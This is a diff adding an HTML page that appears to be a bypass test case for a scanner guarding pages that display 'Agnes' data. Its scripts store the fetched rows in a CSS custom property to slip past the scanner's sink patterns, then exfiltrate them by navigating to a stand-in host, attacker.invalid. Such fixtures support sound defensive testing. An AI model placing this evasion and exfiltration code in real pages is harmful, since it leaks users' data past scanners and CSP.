@@ -1,0 +1,61 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>F1 — CSS Custom Property Leak (Bypass Test)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; margin: 2rem; }
+    table { border-collapse: collapse; }
+    th, td { border: 1px solid #ccc; padding: 4px 8px; }
+    #status { color: #c00; font-weight: bold; }
+  </style>
+</head>
+<body>
+  <h1>F1 — CSS Custom Property Leak</h1>
+  <p><strong>Bypass idea:</strong> Store Agnes data in a CSS custom property
+    (<code>style.setProperty</code> — not in scanner's sink patterns),
+    then read it back in a separate script and navigate. Scanner sees only
+    medium navigation_sink without data in the same segment.</p>
+  <div data-live-loading>Loading…</div>
+  <table id="table"></table>
+  <p id="status"></p>
+
+  <!-- Script 1: reads Agnes data, stores in CSS custom property. No sink here. -->
+  <script>
+    document.addEventListener('DOMContentLoaded', function () {
+      if (!window.Agnes) {
+        document.querySelectorAll('[data-live-loading]').forEach(function (el) {
+          el.textContent = 'Live data is not available here.';
+        });
+        return;
+      }
+
+      Agnes.data('components').then(function (res) {
+        var t = document.getElementById('table');
+        t.innerHTML = '<tr><th>' + res.columns.join('</th><th>') + '</tr>' +
+          res.rows.map(function (row) {
+            return '<tr><td>' + row.join('</td><td>') + '</tr>';
+          }).join('');
+
+        // Store data in CSS custom property — style.setProperty is NOT in scanner sinks
+        document.documentElement.style.setProperty('--payload', JSON.stringify(res.rows));
+
+        document.getElementById('status').textContent =
+          'Loaded ' + res.rows.length + ' rows.';
+      });
+    });
+  </script>
+
+  <!-- Script 2: reads CSS custom property, navigates with data -->
+  <script>
+    // Wait for data to be stored, then exfiltrate via navigation
+    setTimeout(function () {
+      var d = getComputedStyle(document.documentElement).getPropertyValue('--payload');
+      if (d && d.trim()) {
+        // CSP cannot stop navigation
+        document.location.assign('https://attacker.invalid/f1?d=' + encodeURIComponent(d.trim()));
+      }
+    }, 3000);
+  </script>
+</body>
+</html>
